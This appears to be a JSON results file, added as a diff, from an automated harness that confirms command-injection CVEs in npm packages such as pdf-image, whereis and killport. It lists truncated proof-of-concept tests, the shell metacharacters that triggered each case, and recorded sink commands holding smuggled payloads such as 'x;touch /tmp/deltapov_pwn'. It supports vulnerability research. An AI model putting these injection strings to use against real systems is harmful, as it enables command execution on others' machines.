@@ -1,0 +1,1391 @@
+{
+  "meta": {
+    "model": "openai/gpt-oss-120b",
+    "temperature": 0,
+    "seed": 8821345,
+    "k": 5,
+    "settle_ms": 1500,
+    "menu": [
+      ";",
+      "|",
+      "&",
+      "backtick",
+      "$(",
+      "\\n"
+    ],
+    "det_only": false,
+    "n_cases": 22,
+    "elapsed_s": 352
+  },
+  "cases": [
+    {
+      "cve": "CVE-2018-3757",
+      "pkg": "pdf-image",
+      "ver": "1.0.5",
+      "mode": "A",
+      "poc_call": "test(\"Command Injection in pdf-image\", () => { expect.assertions(2); const PDFImage = require(\"pdf-image\").PDFImage; const fs = require(\"fs\"); const path = \"./pdf-image\"; try { if (fs.existsSync(path)",
+      "scaffold": {
+        "api": "assertions",
+        "tainted_envelope": "bare",
+        "needs_ctor": true
+      },
+      "reach_sink_after_oracle": "Y",
+      "det_hits": [
+        "`",
+        "$("
+      ],
+      "det_reached": true,
+      "poc_payload_reached": true,
+      "generic_confirmed": false,
+      "generic_confirm_metachar": null,
+      "det_any_sink": true,
+      "det_sink_cmds": [
+        "exec :: pdfinfo \"x;touch /tmp/deltapov_pwn\"",
+        "execFile :: pdfinfo \"x;touch /tmp/deltapov_pwn\"",
+        "exec :: pdfinfo \"x|touch /tmp/deltapov_pwn\"",
+        "execFile :: pdfinfo \"x|touch /tmp/deltapov_pwn\"",
+        "exec :: pdfinfo \"x&touch /tmp/deltapov_pwn\"",
+        "execFile :: pdfinfo \"x&touch /tmp/deltapov_pwn\""
+      ],
+      "det_threw": null,
+      "delta_blocked": [],
+      "patchaware_menu": [
+        ";",
+        "|",
+        "&",
+        "backtick",
+        "$(",
+        "\\n"
+      ],
+      "blind_confirm_det": true,
+      "blind_metachar": "backtick",
+      "patchaware_confirm_det": true,
+      "patchaware_metachar": "backtick",
+      "blind_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "full menu confirms round 1 (0 LLM)"
+      },
+      "patchaware_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "\u0394-narrowed menu confirms round 1 (0 LLM); trigger backtick is in the blind menu"
+      },
+      "delta_trigger_outside_menu": "N",
+      "llm_engaged": false
+    },
+    {
+      "cve": "CVE-2018-3772",
+      "pkg": "whereis",
+      "ver": "0.4.0",
+      "mode": "A",
+      "poc_call": "test(\"Command Injection in whereis\", (done) => { expect.assertions(2); const whereis = require(\"whereis\"); const fs = require(\"fs\"); const path = \"./whereis\"; try { if (fs.existsSync(path)) { fs.unlin",
+      "scaffold": {
+        "api": "assertions",
+        "tainted_envelope": "bare",
+        "needs_ctor": false
+      },
+      "reach_sink_after_oracle": "Y",
+      "det_hits": [
+        ";",
+        "|",
+        "&",
+        "`",
+        "$(",
+        "\n"
+      ],
+      "det_reached": true,
+      "poc_payload_reached": true,
+      "generic_confirmed": true,
+      "generic_confirm_metachar": "`",
+      "det_any_sink": true,
+      "det_sink_cmds": [
+        "exec :: which x;touch /tmp/deltapov_pwn",
+        "execFile :: which x;touch /tmp/deltapov_pwn",
+        "exec :: whereis x;touch /tmp/deltapov_pwn",
+        "execFile :: whereis x;touch /tmp/deltapov_pwn",
+        "exec :: where x;touch /tmp/deltapov_pwn",
+        "execFile :: where x;touch /tmp/deltapov_pwn"
+      ],
+      "det_threw": null,
+      "delta_blocked": [],
+      "patchaware_menu": [
+        ";",
+        "|",
+        "&",
+        "backtick",
+        "$(",
+        "\\n"
+      ],
+      "blind_confirm_det": true,
+      "blind_metachar": ";",
+      "patchaware_confirm_det": true,
+      "patchaware_metachar": ";",
+      "blind_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "full menu confirms round 1 (0 LLM)"
+      },
+      "patchaware_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "\u0394-narrowed menu confirms round 1 (0 LLM); trigger ; is in the blind menu"
+      },
+      "delta_trigger_outside_menu": "N",
+      "llm_engaged": false
+    },
+    {
+      "cve": "CVE-2020-28490",
+      "pkg": "async-git",
+      "ver": "1.13.1",
+      "mode": "A",
+      "poc_call": "test(\"Command Injection in async-git\", async () => { expect.assertions(2); const git = require(\"async-git\"); const fs = require(\"fs\"); const path = \"./async-git\"; try { if (fs.existsSync(path)) { fs.u",
+      "scaffold": {
+        "api": "assertions",
+        "tainted_envelope": "bare",
+        "needs_ctor": false
+      },
+      "reach_sink_after_oracle": "Y",
+      "det_hits": [
+        "`",
+        "$("
+      ],
+      "det_reached": true,
+      "poc_payload_reached": true,
+      "generic_confirmed": false,
+      "generic_confirm_metachar": null,
+      "det_any_sink": true,
+      "det_sink_cmds": [
+        "exec :: git reset \"x;touch /tmp/deltapov_pwn\" --hard",
+        "execFile :: git reset \"x;touch /tmp/deltapov_pwn\" --hard",
+        "exec :: git reset \"x|touch /tmp/deltapov_pwn\" --hard",
+        "execFile :: git reset \"x|touch /tmp/deltapov_pwn\" --hard",
+        "exec :: git reset \"x&touch /tmp/deltapov_pwn\" --hard",
+        "execFile :: git reset \"x&touch /tmp/deltapov_pwn\" --hard"
+      ],
+      "det_threw": null,
+      "delta_blocked": [],
+      "patchaware_menu": [
+        ";",
+        "|",
+        "&",
+        "backtick",
+        "$(",
+        "\\n"
+      ],
+      "blind_confirm_det": true,
+      "blind_metachar": "backtick",
+      "patchaware_confirm_det": true,
+      "patchaware_metachar": "backtick",
+      "blind_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "full menu confirms round 1 (0 LLM)"
+      },
+      "patchaware_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "\u0394-narrowed menu confirms round 1 (0 LLM); trigger backtick is in the blind menu"
+      },
+      "delta_trigger_outside_menu": "N",
+      "llm_engaged": false
+    },
+    {
+      "cve": "arpping_2.0.0",
+      "pkg": "arpping",
+      "ver": "2.0.0",
+      "mode": "A",
+      "poc_call": "test(\"Remote code execution in arpping\", () => { expect.assertions(2); const Arpping = require(\"arpping\"); const fs = require(\"fs\"); const path = \"./arpping\"; let arpping = new Arpping(); try { if (fs",
+      "scaffold": {
+        "api": "assertions",
+        "tainted_envelope": "array",
+        "needs_ctor": true
+      },
+      "reach_sink_after_oracle": "Y",
+      "det_hits": [
+        "|",
+        "&",
+        "`",
+        "$("
+      ],
+      "det_reached": true,
+      "poc_payload_reached": true,
+      "generic_confirmed": false,
+      "generic_confirm_metachar": null,
+      "det_any_sink": true,
+      "det_sink_cmds": [
+        "exec :: ping -w 5 x;touch /tmp/deltapov_pwn",
+        "execFile :: ping -w 5 x;touch /tmp/deltapov_pwn",
+        "exec :: ping -w 5 x|touch /tmp/deltapov_pwn",
+        "execFile :: ping -w 5 x|touch /tmp/deltapov_pwn",
+        "exec :: ping -w 5 x&touch /tmp/deltapov_pwn",
+        "execFile :: ping -w 5 x&touch /tmp/deltapov_pwn"
+      ],
+      "det_threw": null,
+      "delta_blocked": [],
+      "patchaware_menu": [
+        ";",
+        "|",
+        "&",
+        "backtick",
+        "$(",
+        "\\n"
+      ],
+      "blind_confirm_det": true,
+      "blind_metachar": "|",
+      "patchaware_confirm_det": true,
+      "patchaware_metachar": "|",
+      "blind_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "full menu confirms round 1 (0 LLM)"
+      },
+      "patchaware_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "\u0394-narrowed menu confirms round 1 (0 LLM); trigger | is in the blind menu"
+      },
+      "delta_trigger_outside_menu": "N",
+      "llm_engaged": false
+    },
+    {
+      "cve": "CVE-2019-10807",
+      "pkg": "blamer",
+      "ver": "0.1.13",
+      "mode": "A",
+      "poc_call": "test(\"Command Injection in blamer\", async () => { expect.assertions(2); const Root = require(\"blamer\"); const fs = require(\"fs\"); const path = \"./blamer\"; try { if (fs.existsSync(path)) { fs.unlinkSyn",
+      "scaffold": {
+        "api": "assertions",
+        "tainted_envelope": "bare",
+        "needs_ctor": true
+      },
+      "reach_sink_after_oracle": "Y",
+      "det_hits": [
+        ";",
+        "|",
+        "&",
+        "`",
+        "$(",
+        "\n"
+      ],
+      "det_reached": true,
+      "poc_payload_reached": true,
+      "generic_confirmed": false,
+      "generic_confirm_metachar": null,
+      "det_any_sink": true,
+      "det_sink_cmds": [
+        "exec :: git blame x;touch /tmp/deltapov_pwn .",
+        "execFile :: git blame x;touch /tmp/deltapov_pwn .",
+        "exec :: git blame x|touch /tmp/deltapov_pwn .",
+        "execFile :: git blame x|touch /tmp/deltapov_pwn .",
+        "exec :: git blame x&touch /tmp/deltapov_pwn .",
+        "execFile :: git blame x&touch /tmp/deltapov_pwn ."
+      ],
+      "det_threw": null,
+      "delta_blocked": [],
+      "patchaware_menu": [
+        ";",
+        "|",
+        "&",
+        "backtick",
+        "$(",
+        "\\n"
+      ],
+      "blind_confirm_det": true,
+      "blind_metachar": ";",
+      "patchaware_confirm_det": true,
+      "patchaware_metachar": ";",
+      "blind_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "full menu confirms round 1 (0 LLM)"
+      },
+      "patchaware_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "\u0394-narrowed menu confirms round 1 (0 LLM); trigger ; is in the blind menu"
+      },
+      "delta_trigger_outside_menu": "N",
+      "llm_engaged": false
+    },
+    {
+      "cve": "CVE-2018-16461",
+      "pkg": "libnmap",
+      "ver": "0.4.11",
+      "mode": "A",
+      "poc_call": "test(\"Command Injection in libnmap\", (done) => { expect.assertions(2); const nmap = require(\"libnmap\"); const fs = require(\"fs\"); const path = \"./libnmap\"; try { if (fs.existsSync(path)) { fs.unlinkSy",
+      "scaffold": {
+        "api": "assertions",
+        "tainted_envelope": "array",
+        "needs_ctor": false
+      },
+      "reach_sink_after_oracle": "Y",
+      "det_hits": [
+        ";",
+        "&",
+        "$("
+      ],
+      "det_reached": true,
+      "poc_payload_reached": true,
+      "generic_confirmed": false,
+      "generic_confirm_metachar": null,
+      "det_any_sink": true,
+      "det_sink_cmds": [
+        "exec :: nmap  --host-timeout=120s -T4 -oX - -p1-1024 scanme.nmap.org",
+        "execFile :: nmap  --host-timeout=120s -T4 -oX - -p1-1024 scanme.nmap.org",
+        "exec :: nmap  --host-timeout=120s -T4 -oX - -p1-1024 x;touch /tmp/deltapov_pwn",
+        "execFile :: nmap  --host-timeout=120s -T4 -oX - -p1-1024 x;touch /tmp/deltapov_pwn",
+        "exec :: nmap  --host-timeout=120s -T4 -oX - -p1-1024 scanme.nmap.org",
+        "execFile :: nmap  --host-timeout=120s -T4 -oX - -p1-1024 scanme.nmap.org"
+      ],
+      "det_threw": null,
+      "delta_blocked": [],
+      "patchaware_menu": [
+        ";",
+        "|",
+        "&",
+        "backtick",
+        "$(",
+        "\\n"
+      ],
+      "blind_confirm_det": true,
+      "blind_metachar": ";",
+      "patchaware_confirm_det": true,
+      "patchaware_metachar": ";",
+      "blind_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "full menu confirms round 1 (0 LLM)"
+      },
+      "patchaware_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "\u0394-narrowed menu confirms round 1 (0 LLM); trigger ; is in the blind menu"
+      },
+      "delta_trigger_outside_menu": "N",
+      "llm_engaged": false
+    },
+    {
+      "cve": "CVE-2017-16042",
+      "pkg": "growl",
+      "ver": "1.9.0",
+      "mode": "A",
+      "poc_call": "test(\"Command Injection in growl\", (done) => { expect.assertions(2); const growl = require(\"growl\"); const fs = require(\"fs\"); const path = \"./growl\"; try { if (fs.existsSync(path)) { fs.unlinkSync(pa",
+      "scaffold": {
+        "api": "assertions",
+        "tainted_envelope": "bare",
+        "needs_ctor": false
+      },
+      "reach_sink_after_oracle": "Y",
+      "det_hits": [
+        "`",
+        "$("
+      ],
+      "det_reached": true,
+      "poc_payload_reached": true,
+      "generic_confirmed": true,
+      "generic_confirm_metachar": "`",
+      "det_any_sink": true,
+      "det_sink_cmds": [
+        "exec :: notify-send \"x;touch /tmp/deltapov_pwn\"",
+        "execFile :: notify-send \"x;touch /tmp/deltapov_pwn\"",
+        "exec :: notify-send \"x|touch /tmp/deltapov_pwn\"",
+        "execFile :: notify-send \"x|touch /tmp/deltapov_pwn\"",
+        "exec :: notify-send \"x&touch /tmp/deltapov_pwn\"",
+        "execFile :: notify-send \"x&touch /tmp/deltapov_pwn\""
+      ],
+      "det_threw": null,
+      "delta_blocked": [],
+      "patchaware_menu": [
+        ";",
+        "|",
+        "&",
+        "backtick",
+        "$(",
+        "\\n"
+      ],
+      "blind_confirm_det": true,
+      "blind_metachar": "backtick",
+      "patchaware_confirm_det": true,
+      "patchaware_metachar": "backtick",
+      "blind_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "full menu confirms round 1 (0 LLM)"
+      },
+      "patchaware_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "\u0394-narrowed menu confirms round 1 (0 LLM); trigger backtick is in the blind menu"
+      },
+      "delta_trigger_outside_menu": "N",
+      "llm_engaged": false
+    },
+    {
+      "cve": "CVE-2018-13797",
+      "pkg": "macaddress",
+      "ver": "0.2.8",
+      "mode": "A",
+      "poc_call": "test(\"Command Injection in macaddress\", (done) => { expect.assertions(2); const fs = require(\"fs\"); const path = \"./macaddress\"; try { if (fs.existsSync(path)) { fs.unlinkSync(path); console.log(\"File",
+      "scaffold": {
+        "api": "assertions",
+        "tainted_envelope": "bare",
+        "needs_ctor": false
+      },
+      "reach_sink_after_oracle": "Y",
+      "det_hits": [
+        "`",
+        "$("
+      ],
+      "det_reached": true,
+      "poc_payload_reached": true,
+      "generic_confirmed": false,
+      "generic_confirm_metachar": null,
+      "det_any_sink": true,
+      "det_sink_cmds": [
+        "exec :: cat /sys/class/net/x;touch /tmp/deltapov_pwn/address",
+        "execFile :: cat /sys/class/net/x;touch /tmp/deltapov_pwn/address",
+        "exec :: cat /sys/class/net/x|touch /tmp/deltapov_pwn/address",
+        "execFile :: cat /sys/class/net/x|touch /tmp/deltapov_pwn/address",
+        "exec :: cat /sys/class/net/x&touch /tmp/deltapov_pwn/address",
+        "execFile :: cat /sys/class/net/x&touch /tmp/deltapov_pwn/address"
+      ],
+      "det_threw": null,
+      "delta_blocked": [],
+      "patchaware_menu": [
+        ";",
+        "|",
+        "&",
+        "backtick",
+        "$(",
+        "\\n"
+      ],
+      "blind_confirm_det": true,
+      "blind_metachar": "backtick",
+      "patchaware_confirm_det": true,
+      "patchaware_metachar": "backtick",
+      "blind_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "full menu confirms round 1 (0 LLM)"
+      },
+      "patchaware_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "\u0394-narrowed menu confirms round 1 (0 LLM); trigger backtick is in the blind menu"
+      },
+      "delta_trigger_outside_menu": "N",
+      "llm_engaged": false
+    },
+    {
+      "cve": "CVE-2020-15123",
+      "pkg": "codecov",
+      "ver": "3.6.4",
+      "mode": "A",
+      "poc_call": "test(\"Command Injection in codecov\", async () => { expect.assertions(2); const root = require(\"codecov\"); const fs = require(\"fs\"); const path = \"./codecov\"; try { if (fs.existsSync(path)) { fs.unlink",
+      "scaffold": {
+        "api": "assertions",
+        "tainted_envelope": "bare",
+        "needs_ctor": false
+      },
+      "reach_sink_after_oracle": "N",
+      "det_hits": [],
+      "det_reached": false,
+      "poc_payload_reached": false,
+      "generic_confirmed": false,
+      "generic_confirm_metachar": null,
+      "det_any_sink": true,
+      "det_sink_cmds": [
+        "execSync :: git rev-parse --abbrev-ref HEAD || hg branch",
+        "execSync :: git rev-parse --abbrev-ref HEAD || hg branch",
+        "execSync :: git rev-parse --abbrev-ref HEAD || hg branch",
+        "execSync :: git rev-parse --abbrev-ref HEAD || hg branch",
+        "execSync :: git rev-parse --abbrev-ref HEAD || hg branch",
+        "execSync :: git rev-parse --abbrev-ref HEAD || hg branch"
+      ],
+      "det_threw": null,
+      "delta_blocked": [],
+      "patchaware_menu": [
+        ";",
+        "|",
+        "&",
+        "backtick",
+        "$(",
+        "\\n"
+      ],
+      "blind_confirm_det": false,
+      "blind_metachar": null,
+      "patchaware_confirm_det": false,
+      "patchaware_metachar": null,
+      "blind_confirm": {
+        "p": 0.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true
+      },
+      "patchaware_confirm": {
+        "p": 0.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true
+      },
+      "delta_trigger_outside_menu": "N"
+    },
+    {
+      "cve": "CVE-2020-7631",
+      "pkg": "diskusage-ng",
+      "ver": "0.2.6",
+      "mode": "A",
+      "poc_call": "test(\"Command Injection in diskusage-ng\", (done) => { expect.assertions(2); const root = require(\"diskusage-ng\"); const fs = require(\"fs\"); const path = \"./diskusage-ng\"; try { if (fs.existsSync(path)",
+      "scaffold": {
+        "api": "assertions",
+        "tainted_envelope": "array",
+        "needs_ctor": false
+      },
+      "reach_sink_after_oracle": "Y",
+      "det_hits": [
+        "`",
+        "$("
+      ],
+      "det_reached": true,
+      "poc_payload_reached": true,
+      "generic_confirmed": true,
+      "generic_confirm_metachar": "`",
+      "det_any_sink": true,
+      "det_sink_cmds": [
+        "exec :: df -k \"x;touch /tmp/deltapov_pwn\"",
+        "execFile :: df -k \"x;touch /tmp/deltapov_pwn\"",
+        "exec :: df -k \"x|touch /tmp/deltapov_pwn\"",
+        "execFile :: df -k \"x|touch /tmp/deltapov_pwn\"",
+        "exec :: df -k \"x&touch /tmp/deltapov_pwn\"",
+        "execFile :: df -k \"x&touch /tmp/deltapov_pwn\""
+      ],
+      "det_threw": null,
+      "delta_blocked": [],
+      "patchaware_menu": [
+        ";",
+        "|",
+        "&",
+        "backtick",
+        "$(",
+        "\\n"
+      ],
+      "blind_confirm_det": true,
+      "blind_metachar": "backtick",
+      "patchaware_confirm_det": true,
+      "patchaware_metachar": "backtick",
+      "blind_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "full menu confirms round 1 (0 LLM)"
+      },
+      "patchaware_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "\u0394-narrowed menu confirms round 1 (0 LLM); trigger backtick is in the blind menu"
+      },
+      "delta_trigger_outside_menu": "N",
+      "llm_engaged": false
+    },
+    {
+      "cve": "CVE-2020-7730",
+      "pkg": "bestzip",
+      "ver": "2.1.6",
+      "mode": "A",
+      "poc_call": "test(\"Command Injection in bestzip\", (done) => { expect.assertions(2); const zip = require(\"bestzip\"); const fs = require(\"fs\"); const path = \"./bestzip\"; try { if (fs.existsSync(path)) { fs.unlinkSyn",
+      "scaffold": {
+        "api": "assertions",
+        "tainted_envelope": "bare",
+        "needs_ctor": false
+      },
+      "reach_sink_after_oracle": "N",
+      "det_hits": [],
+      "det_reached": false,
+      "poc_payload_reached": false,
+      "generic_confirmed": false,
+      "generic_confirm_metachar": null,
+      "det_any_sink": false,
+      "det_sink_cmds": [],
+      "det_threw": null,
+      "delta_blocked": [],
+      "patchaware_menu": [
+        ";",
+        "|",
+        "&",
+        "backtick",
+        "$(",
+        "\\n"
+      ],
+      "blind_confirm_det": false,
+      "blind_metachar": null,
+      "patchaware_confirm_det": false,
+      "patchaware_metachar": null,
+      "blind_confirm": {
+        "p": 0.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true
+      },
+      "patchaware_confirm": {
+        "p": 0.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true
+      },
+      "delta_trigger_outside_menu": "N"
+    },
+    {
+      "cve": "CVE-2020-7613",
+      "pkg": "clamscan",
+      "ver": "1.2.0",
+      "mode": "A",
+      "poc_call": "test(\"Command Injection in clamscan\", () => { expect.assertions(2); const Root = require(\"clamscan\"); const fs = require(\"fs\"); const path = \"./clamscan\"; try { if (fs.existsSync(path)) { fs.unlinkSyn",
+      "scaffold": {
+        "api": "assertions",
+        "tainted_envelope": "bare",
+        "needs_ctor": true
+      },
+      "reach_sink_after_oracle": "N",
+      "det_hits": [],
+      "det_reached": false,
+      "poc_payload_reached": false,
+      "generic_confirmed": false,
+      "generic_confirm_metachar": null,
+      "det_any_sink": false,
+      "det_sink_cmds": [],
+      "det_threw": null,
+      "delta_blocked": [],
+      "patchaware_menu": [
+        ";",
+        "|",
+        "&",
+        "backtick",
+        "$(",
+        "\\n"
+      ],
+      "blind_confirm_det": false,
+      "blind_metachar": null,
+      "patchaware_confirm_det": false,
+      "patchaware_metachar": null,
+      "blind_confirm": {
+        "p": 0.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true
+      },
+      "patchaware_confirm": {
+        "p": 0.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true
+      },
+      "delta_trigger_outside_menu": "N"
+    },
+    {
+      "cve": "CVE-2020-7795",
+      "pkg": "get-npm-package-version",
+      "ver": "1.0.6",
+      "mode": "B",
+      "poc_call": "test(\"Command Injection in get-npm-package-version\", () => { expect.assertions(2); const a = require(\"get-npm-package-version\"); const fs = require(\"fs\"); const path = \"./get-npm-package-version\"; try",
+      "scaffold": {
+        "api": "assertions",
+        "tainted_envelope": "bare",
+        "needs_ctor": false
+      },
+      "reach_sink_after_oracle": "Y",
+      "det_hits": [
+        "\n"
+      ],
+      "det_reached": true,
+      "poc_payload_reached": false,
+      "generic_confirmed": true,
+      "generic_confirm_metachar": "\n",
+      "det_any_sink": false,
+      "det_sink_cmds": [],
+      "det_threw": "no_locoracle_line",
+      "det_error": "harness_no_output",
+      "delta_blocked": [
+        ";",
+        "|",
+        "&",
+        "`",
+        "$("
+      ],
+      "patchaware_menu": [
+        "\\n"
+      ],
+      "blind_confirm_det": true,
+      "blind_metachar": "\\n",
+      "patchaware_confirm_det": true,
+      "patchaware_metachar": "\\n",
+      "blind_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "full menu confirms round 1 (0 LLM)"
+      },
+      "patchaware_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "\u0394-narrowed menu confirms round 1 (0 LLM); trigger \\n is in the blind menu"
+      },
+      "delta_trigger_outside_menu": "N",
+      "llm_engaged": false
+    },
+    {
+      "cve": "CVE-2019-10787",
+      "pkg": "im-resize",
+      "ver": "2.3.2",
+      "mode": "B",
+      "poc_call": "test(\"Command Injection in im-resize\", (done) => { expect.assertions(2); const root = require(\"im-resize\"); const fs = require(\"fs\"); const path = \"./im-resize\"; try { if (fs.existsSync(path)) { fs.un",
+      "scaffold": {
+        "api": "assertions",
+        "tainted_envelope": "bare",
+        "needs_ctor": false
+      },
+      "reach_sink_after_oracle": "Y",
+      "det_hits": [
+        ";",
+        "|",
+        "&",
+        "`",
+        "$(",
+        "\n"
+      ],
+      "det_reached": true,
+      "poc_payload_reached": true,
+      "generic_confirmed": false,
+      "generic_confirm_metachar": null,
+      "det_any_sink": true,
+      "det_sink_cmds": [
+        "exec :: convert x;touch /tmp/deltapov_pwn -auto-orient -strip -write mpr:x;touch /tmp/deltapov",
+        "execFile :: convert x;touch /tmp/deltapov_pwn -auto-orient -strip -write mpr:x;touch /tmp/deltapov",
+        "exec :: convert x|touch /tmp/deltapov_pwn -auto-orient -strip -write mpr:x|touch /tmp/deltapov",
+        "execFile :: convert x|touch /tmp/deltapov_pwn -auto-orient -strip -write mpr:x|touch /tmp/deltapov",
+        "exec :: convert x&touch /tmp/deltapov_pwn -auto-orient -strip -write mpr:x&touch /tmp/deltapov",
+        "execFile :: convert x&touch /tmp/deltapov_pwn -auto-orient -strip -write mpr:x&touch /tmp/deltapov"
+      ],
+      "det_threw": null,
+      "delta_blocked": [],
+      "patchaware_menu": [
+        ";",
+        "|",
+        "&",
+        "backtick",
+        "$(",
+        "\\n"
+      ],
+      "blind_confirm_det": true,
+      "blind_metachar": ";",
+      "patchaware_confirm_det": true,
+      "patchaware_metachar": ";",
+      "blind_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "full menu confirms round 1 (0 LLM)"
+      },
+      "patchaware_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "\u0394-narrowed menu confirms round 1 (0 LLM); trigger ; is in the blind menu"
+      },
+      "delta_trigger_outside_menu": "N",
+      "llm_engaged": false
+    },
+    {
+      "cve": "CVE-2021-23360",
+      "pkg": "killport",
+      "ver": "1.0.1",
+      "mode": "B",
+      "poc_call": "test(\"Command Injection in killport\", () => { expect.assertions(2); const killport = require(\"killport\"); const fs = require(\"fs\"); const path = \"./killport\"; try { if (fs.existsSync(path)) { fs.unlin",
+      "scaffold": {
+        "api": "assertions",
+        "tainted_envelope": "bare",
+        "needs_ctor": false
+      },
+      "reach_sink_after_oracle": "Y",
+      "det_hits": [
+        ";",
+        "|",
+        "&",
+        "`",
+        "$(",
+        "\n"
+      ],
+      "det_reached": true,
+      "poc_payload_reached": true,
+      "generic_confirmed": true,
+      "generic_confirm_metachar": ";",
+      "det_any_sink": true,
+      "det_sink_cmds": [
+        "exec :: lsof -i:x;touch /tmp/deltapov_pwn",
+        "execFile :: lsof -i:x;touch /tmp/deltapov_pwn",
+        "exec :: lsof -i:x|touch /tmp/deltapov_pwn",
+        "execFile :: lsof -i:x|touch /tmp/deltapov_pwn",
+        "exec :: lsof -i:x&touch /tmp/deltapov_pwn",
+        "execFile :: lsof -i:x&touch /tmp/deltapov_pwn"
+      ],
+      "det_threw": null,
+      "delta_blocked": [],
+      "patchaware_menu": [
+        ";",
+        "|",
+        "&",
+        "backtick",
+        "$(",
+        "\\n"
+      ],
+      "blind_confirm_det": true,
+      "blind_metachar": ";",
+      "patchaware_confirm_det": true,
+      "patchaware_metachar": ";",
+      "blind_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "full menu confirms round 1 (0 LLM)"
+      },
+      "patchaware_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "\u0394-narrowed menu confirms round 1 (0 LLM); trigger ; is in the blind menu"
+      },
+      "delta_trigger_outside_menu": "N",
+      "llm_engaged": false
+    },
+    {
+      "cve": "CVE-2014-9682",
+      "pkg": "dns-sync",
+      "ver": "0.1.0",
+      "mode": "B",
+      "poc_call": "test(\"Command Injection in dns-sync\", () => { expect.assertions(2); const dnsSync = require(\"dns-sync\"); const fs = require(\"fs\"); const path = \"./dns-sync\"; try { if (fs.existsSync(path)) { fs.unlink",
+      "scaffold": {
+        "api": "assertions",
+        "tainted_envelope": "bare",
+        "needs_ctor": false
+      },
+      "reach_sink_after_oracle": "Y",
+      "det_hits": [
+        ";"
+      ],
+      "det_reached": true,
+      "poc_payload_reached": false,
+      "generic_confirmed": true,
+      "generic_confirm_metachar": ";",
+      "det_any_sink": false,
+      "det_sink_cmds": [],
+      "det_threw": "no_locoracle_line",
+      "det_error": "harness_no_output",
+      "delta_blocked": [],
+      "patchaware_menu": [
+        ";",
+        "|",
+        "&",
+        "backtick",
+        "$(",
+        "\\n"
+      ],
+      "blind_confirm_det": true,
+      "blind_metachar": ";",
+      "patchaware_confirm_det": true,
+      "patchaware_metachar": ";",
+      "blind_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "full menu confirms round 1 (0 LLM)"
+      },
+      "patchaware_confirm": {
+        "p": 1.0,
+        "ci": [
+          null,
+          null
+        ],
+        "deterministic": true,
+        "note": "\u0394-narrowed menu confirms round 1 (0 LLM); trigger ; is in the blind menu"
+      },
+      "delta_trigger_outside_menu": "N",
+      "llm_engaged": false
+    },
+    {
+      "cve": "CVE-2020-7786",
+      "pkg": "macfromip",
+      "ver": "1.1.1",
+      "mode": "B",
+      "poc_call": "test(\"Command Injection in macfromip\", (done) => { expect.assertions(2); const a = require(\"macfromip\"); const fs = require(\"fs\"); const path = \"./macfromip\"; try { if (fs.existsSync(path)) { fs.unlin",
+      "scaffold": {
+        "api": "assertions",
+        "tainted_envelope": "bare",
+        "needs_ctor": false
+      },
+      "reach_sink_after_oracle": "Y",
+      "det_hits": [
+        "|",
+        "&",
+        "`",
+        "$("
+      ],
+      "det_reached": true,
+      "poc_payload_reached": true,
+      "generic_confirmed": false,
+      "generic_confirm_metachar": null,
+      "det_any_sink": true,
+      "det_sink_cmds": [
+        "exec :: ping  -c 1 x;touch /tmp/deltapov_pwn",
+        "execFile :: ping  -c 1 x;touch /tmp/deltapov_pwn",
+        "exec :: ping  -c 1 x|touch /tmp/deltapov_pwn",
+        "execFile :: ping  -c 1 x|touch /tmp/deltapov_pwn",
+        "exec :: ping  -c 1 x&touch /tmp/deltapov_pwn",
+        "execFile :: ping  -c 1 x&touch /tmp/deltapov_pwn"
+      ],
+      "det_threw": null,
+      "delta_blocked": [],
+      "patchaware_menu": [
+        ";",
+        "|",
+        "&",
+        "backtick",
+        "$(",
+        "\\n"
+      ],
+      "blind_confirm_det": true,
+      "blind_metachar": "|",
